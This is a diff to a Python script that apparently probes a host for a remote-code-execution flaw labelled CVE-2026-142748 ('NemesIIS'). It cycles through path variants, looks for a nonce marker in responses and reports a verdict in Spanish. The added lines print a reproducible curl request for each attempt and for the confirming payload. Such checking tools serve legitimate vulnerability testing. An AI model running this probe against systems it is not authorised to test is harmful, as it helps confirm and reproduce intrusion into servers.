@@ -59,9 +59,12 @@ def main():
         hdr = re.search(rb"(?im)^x-nemesiis:[ \t]*" + nonce.encode() + rb"[ \t]*\r?$", head)
         title = re.search(rb"<title>(.*?)</title>", body, re.S)
         tnote = title.group(1).decode("latin-1", "replace").strip() if title else ""
+        scheme = "https" if tls else "http"
+        curl_cmd = f"curl -sk --http1.1 --path-as-is -D - -o /dev/null '{scheme}://{host}:{port}{path}'"
         print(f"[{i}/{len(VEH)}] {d[:55]:55} page={page:14} -> {status}  {('['+tnote+']') if tnote else ''}")
+        print(f"          payload: GET {path}")
         rec = dict(n=i, winsxs=d, page=page, status=status, title=tnote,
-                    request_path=path, request_sha256=hashlib.sha256(req).hexdigest(),
+                    request_path=path, request_curl=curl_cmd, request_sha256=hashlib.sha256(req).hexdigest(),
                     resp_head=head.decode("latin-1", "replace"), resp_body=body[:400].decode("latin-1", "replace"))
         if marker or hdr:
             rec.update(vulnerable=True, marker=("NEMESIIS-RCE:" + marker.group(1).decode()) if marker else None,
@@ -69,6 +72,8 @@ def main():
             results.append(rec)
             vulnerable = rec
             print(f"\n*** VULNERABLE *** marcador confirmado con winsxs={d} page={page}")
+            print(f"    payload que lo confirmo:\n    {curl_cmd}")
+            print(f"    marcador devuelto: {rec.get('marker') or rec.get('header')}")
             break
         results.append(rec)
     print("\n=== resumen de códigos HTTP ===")
@@ -81,6 +86,8 @@ def main():
     print(f"\nevidencia completa guardada en: {out}")
     if vulnerable:
         print(f"\nVEREDICTO: VULNERABLE a CVE-2026-142748 (NemesIIS). winsxs={vulnerable['winsxs']} page={vulnerable['page']}")
+        print(f"Payload para reproducir:\n{vulnerable['request_curl']}")
+        print(f"Marcador esperado en la respuesta: {vulnerable.get('marker') or vulnerable.get('header')}")
     else:
         print(f"\nVEREDICTO: NO CONFIRMADO VULNERABLE tras {len(results)}/{len(VEH)} variantes (ninguna devolvió el marcador).")
     sys.exit(0 if not vulnerable else 1)
